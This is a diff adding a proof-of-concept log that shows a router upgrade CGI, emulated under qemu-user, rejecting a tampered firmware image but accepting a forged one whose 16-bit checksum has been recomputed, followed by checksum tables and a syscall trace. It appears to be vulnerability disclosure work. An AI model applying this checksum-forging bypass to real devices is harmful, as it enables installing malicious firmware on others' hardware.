@@ -1,0 +1,40 @@
+$ ROOTFS=<extracted rootfs>;  IMG=<work>/qemu_user   # images from poc/forge.py (see forge.txt below)
+$ bash poc/run_qemu_user.sh $ROOTFS $IMG $IMG/<image>.bin tampered_no_fix
+== tampered_no_fix: image=tampered.bin HTTP_CONTENT_LENGTH=5398684 exit=0 ms=276
+Content-type: text/html
+
+document.location.replace("../uploadError.html?Status=33")-- stderr --
+
+$ bash poc/run_qemu_user.sh $ROOTFS $IMG $IMG/<image>.bin forged_rechecksum
+== forged_rechecksum: image=forged.bin HTTP_CONTENT_LENGTH=5398684 exit=0 ms=353
+Content-type: text/html
+
+document.location.replace("../upgrading.html")-- stderr --
+
+$ bash poc/run_qemu_user.sh $ROOTFS $IMG $IMG/<image>.bin vendor_original
+== vendor_original: image=vendor.bin HTTP_CONTENT_LENGTH=5398684 exit=0 ms=51
+Content-type: text/html
+
+document.location.replace("../upgrading.html")-- stderr --
+
+vendor.bin    sha256=27e5c6445ca7.. sum16=0x0000 differs_from_vendor_at=-
+tampered.bin  sha256=28d8efc2ed17.. sum16=0xB700 differs_from_vendor_at=0x8001(24->DB)
+forged.bin    sha256=dacf963a3946.. sum16=0x0000 differs_from_vendor_at=0x8001(24->DB),0x526001(29->72)
+
+# poc/run_qemu_user_trace.sh $ROOTFS $IMG $IMG/forged.bin forged_strace  (qemu -strace, pid kept; parent, then the forked child)
+  P write(1,0x2b391fc4,71) = 71
+  P fork() = 2703063
+  C close(0) = 0
+  C close(1) = 0
+  C close(2) = 0
+  P exit(0)
+  C nanosleep(724218368,724218368,0,0,0,0) = 0
+  C fork() = 2750005
+  s execve("/bin/sh",{"sh","-c","prepare_upgrade",NULL}) = -1 errno=8 (Exec format error)
+  s exit(127)
+  C open("/proc/mtd",O_RDONLY) = -1 errno=2 (No such file or directory)
+  --- SIGSEGV {si_signo=SIGSEGV, si_code=1, si_addr=0x00000048} ---
+
+# P = CGI parent (PID 2702717), C = forked child (PID 2703063); execve fails only because qemu-user has no binfmt for
+# the vendor /bin/sh (the command does not exist in the rootfs anyway); no /proc/mtd in the jail -> vendor
+# find_mtd_by_name() dereferences the NULL FILE* (emulation artifact, see README).
